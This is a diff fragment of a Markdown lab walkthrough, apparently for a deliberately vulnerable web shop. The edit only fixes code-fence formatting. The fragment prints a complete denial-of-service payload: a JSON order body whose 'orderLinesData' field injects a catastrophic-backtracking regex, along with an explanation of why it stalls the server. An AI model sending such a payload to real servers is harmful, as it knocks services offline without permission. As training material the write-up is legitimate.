@@ -8,7 +8,7 @@
 5. Create a DoS (Denial of Service) payload: replace the `orderLinesData` value with `/((a+)+)b/.test('aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa')`
  - The `/((a+)+)b/` asks  to group 'a' in all possible ways and then match a 'b' at the end, which is not present, causing catastrophic backtracking.
  - Full payload:
-   `
+   ```
    {
   "cid": "JS0815DE",
   "orderLines": [
@@ -20,7 +20,7 @@
   ],
   "orderLinesData": "/((a+)+)b/.test('aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa')"
   }
-   `
+   ```
 6. The DoS payload causes catastrophic backtracking, exhausting server resources
 
 ### Techniques used
